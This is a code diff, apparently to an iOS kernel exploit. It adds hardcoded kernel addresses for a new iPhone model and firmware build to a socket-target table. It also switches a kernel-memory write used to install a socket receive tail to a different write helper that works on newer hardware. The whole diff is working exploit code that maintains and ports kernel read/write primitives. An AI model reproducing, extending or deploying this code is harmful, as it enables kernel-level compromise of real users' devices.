@@ -219,6 +219,9 @@ static const KRWSocketTarget kSocketTargets[] = {
     {"iphone12,8-24B156", 0xfffffff00acff058ULL,
      0xfffffff007c631b8ULL, 0xfffffff007c631c0ULL,
      0xfffffff00acc0038ULL},
+    {"iphone17,2-24A446", 0xfffffff00b834318ULL,
+     0xfffffff007e8ab48ULL, 0xfffffff007e8ab50ULL,
+     0xfffffff00b7900b8ULL},
 };
 
 static const KRWSocketTarget *SocketTargetForProfile(
@@ -5194,10 +5197,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             // send copies 48 app-supplied bytes through that tail. The copy
             // sets the count, first buffer, tail, and last-record link in
             // one operation before this thread calls receive.
+            // H18 ANE rejects direct writes to heap addresses; use the exact
+            // helper which routes through scratch (kernel image).
             setupWrites |= 1U << 4;
-            if (![self write64MaxAtAddress:socketAddress + 0x90
-                                   value:pageAlias + 0x100
-                                   error:&operationError]) {
+            if (![self write64ExactAtAddress:socketAddress + 0x90
+                                       value:pageAlias + 0x100
+                                       error:&operationError]) {
                 failure = [NSString stringWithFormat:
                     @"receive tail install failed: %@",
                     operationError.localizedDescription ?: @"unknown"];
